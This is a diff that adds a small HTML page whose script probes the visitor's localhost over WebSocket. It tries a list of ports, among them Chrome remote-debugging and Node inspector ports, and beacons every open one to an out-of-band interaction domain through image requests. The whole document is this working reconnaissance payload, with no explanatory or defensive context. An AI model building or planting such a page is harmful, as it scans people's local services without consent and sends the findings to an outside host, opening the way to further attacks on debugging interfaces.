@@ -1,0 +1,19 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>ws</title></head>
+<body>
+<h2>x</h2>
+<script>
+var DOM="dcob7lnqg4g2375n4ij0339wtt711csbk.oast.me";
+function b(x){ (new Image()).src="http://"+DOM+"/w_"+encodeURIComponent(x); }
+var ports=[9222,9223,9229,3000,3001,5000,5001,8000,8001,8080,8081,8888,9000,9001,80,443,4444];
+ports.forEach(function(p){
+  try{
+    var ws=new WebSocket("ws://127.0.0.1:"+p+"/");
+    ws.onopen=function(){ b("wsopen_"+p); };
+    ws.onerror=function(){ };
+    setTimeout(function(){ try{ws.close();}catch(e){} }, 1500);
+  }catch(e){}
+});
+b("wsdone");
+</script>
+</body></html>
